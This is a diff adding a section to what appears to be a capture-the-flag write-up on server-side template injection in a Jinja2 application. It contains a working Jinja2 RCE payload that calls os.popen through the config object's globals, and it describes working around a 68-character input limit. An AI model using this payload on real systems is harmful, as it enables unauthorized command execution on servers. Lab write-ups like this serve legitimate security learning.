@@ -232,6 +232,19 @@ check if something happened:
 Boom we found it!
 
 Now we need a RCE payload:
+```
+{{ config.__class__.from_envvar.__globals__.__builtins__.__import__("os").popen("ls").read() }}
+```
+When I entered I got: 
+<img width="717" height="263" alt="image" src="https://github.com/user-attachments/assets/79759e51-86b9-4e89-ac92-daee05fc82db" />
+So it cuts down my RCE, lets count the original and the after math and then see:
+len(after_cut) = 68
+``` {{ config.__class__.from_envvar.__globals__.__builtins__.__import__( ```
+
+so we need a paylod that is up to 68 char's.
+After a more check I see that it does filter out because I enters aaaa... 98 times and it inserted it.
+
+
 
 
 
